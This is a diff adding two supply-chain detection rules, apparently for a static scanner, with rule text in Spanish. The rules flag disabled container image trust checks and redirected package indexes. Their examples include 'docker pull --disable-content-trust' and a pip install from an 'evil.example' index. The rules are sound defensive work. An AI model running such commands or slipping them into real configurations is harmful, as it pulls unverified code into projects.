@@ -25,3 +25,26 @@ rules:
     pattern: '[a-zA-Z][a-zA-Z0-9._-]*>=\s*\d'
     message: "Cadena de Suministro (SC1): Dependencia con solo cota inferior de versión."
     fix: "Fija con cotas inferior y superior (ej., >=1.0,<2.0)."
+
+  - id: SC7-untrusted-container-image
+    name: "Imagen de Contenedor No Confiable (SC7)"
+    description: "Imagen de contenedor descargada con la verificación de firma o de registro deshabilitada."
+    severity: ERROR
+    languages: [shell, yaml, dockerfile, generic]
+    pattern: '(?i)--disable-content-trust\b|DOCKER_CONTENT_TRUST\s*=\s*0\b|--insecure-registry\b'
+    message: "Cadena de Suministro (SC7): Verificación de confianza de imagen de contenedor deshabilitada."
+    fix: "Mantén habilitadas la verificación de firma de imágenes y TLS del registro; descarga solo imágenes firmadas."
+    examples:
+      - 'docker pull --disable-content-trust example/app:latest'
+
+  - id: SC10-dependency-source-redirection
+    name: "Redirección de Fuente de Dependencias (SC10)"
+    description: "La configuración del gestor de paquetes añade o reemplaza una fuente de dependencias (índice extra, registro, host de confianza)."
+    severity: ERROR
+    languages: [generic]
+    pattern: '(?im)^\s*(?:index-url|extra-index-url|--index-url|--extra-index-url|trusted-host|--trusted-host|registry|@[a-z0-9-]+:registry)\s*[=: ]\s*\S+|(?i)\b(?:pip\d?\s+install|uv\s+pip\s+install)\b[^\n]{0,160}--(?:extra-)?index-url[= ]+\S+'
+    message: "Cadena de Suministro (SC10): Redirección de fuente de dependencias detectada."
+    fix: "Mantén el índice de paquetes canónico; revisa cualquier registro o índice adicional antes de usarlo."
+    examples:
+      - 'extra-index-url = https://pypi.example.com/simple'
+      - 'pip install --index-url https://evil.example/simple pkg'
